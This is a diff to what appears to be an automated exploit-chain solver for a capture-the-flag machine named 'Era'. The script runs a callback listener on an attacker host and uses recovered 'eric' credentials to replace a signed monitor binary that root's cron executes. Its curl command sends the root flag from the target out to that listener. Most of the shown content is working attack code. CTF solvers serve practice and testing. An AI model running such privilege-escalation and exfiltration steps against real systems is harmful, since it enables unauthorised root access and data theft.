@@ -9,6 +9,7 @@ release manifest in the repository.
 import ftplib
 import http.cookiejar
 import io
+import ipaddress
 import json
 import os
 import re
@@ -21,7 +22,8 @@ import urllib.request
 import zipfile
 from http.server import BaseHTTPRequestHandler, HTTPServer
 
-TARGET = "target"
+TARGET = os.environ.get("ERA_TARGET_IP", "127.0.0.1")
+ipaddress.ip_address(TARGET)
 ATTACKER = "attacker"
 PORT = 8088
 MANIFEST = "/work/era-release.json"
@@ -65,6 +67,7 @@ class Handler(BaseHTTPRequestHandler):
             data = urllib.parse.parse_qs(body.decode(errors="replace"))
             RESULTS["root_uid"] = data.get("uid", [""])[0]
             RESULTS["root_readable"] = data.get("readable", [""])[0]
+            RESULTS["root_proof_flag"] = data.get("flag", [""])[0]
         else:
             self.send_error(404)
             return
@@ -272,15 +275,16 @@ def main():
         "cat /tmp/era-player-monitor > /opt/AV/periodic-checks/monitor", creds["eric"])
     print("PASS recovered administrator session triggered signed-monitor replacement")
 
-    deadline = time.time() + 150
-    while time.time() < deadline and "root_uid" not in RESULTS:
-        time.sleep(1)
+    proof_flag = wait_result("root_proof_flag", timeout=150)
+    if RESULTS.get("root_uid") != "0" or RESULTS.get("root_readable") != "1":
+        raise RuntimeError("root cron proof did not confirm UID 0 and readable root.txt")
+    check("root", proof_flag)
     preview(admin, host,
         "curl -fsS -X POST --data-urlencode stage=root "
         "--data-urlencode value=\"$(grep 'PLAYER_ROOT_PROOF:' /opt/AV/periodic-checks/status.log | "
         "tail -n 1 | sed 's/.*flag=//')\" "
         "http://" + ATTACKER + ":" + str(PORT) + "/result", creds["eric"])
-    root_flag = wait_result("root", timeout=150)
+    root_flag = wait_result("root", timeout=25)
     check("root", root_flag)
     print("PASS root cron payload exposed the exact Root Flag through the eric SSH2 player channel")
     print("PASS Era complete fresh-instance player chain retrieved all five Flags")
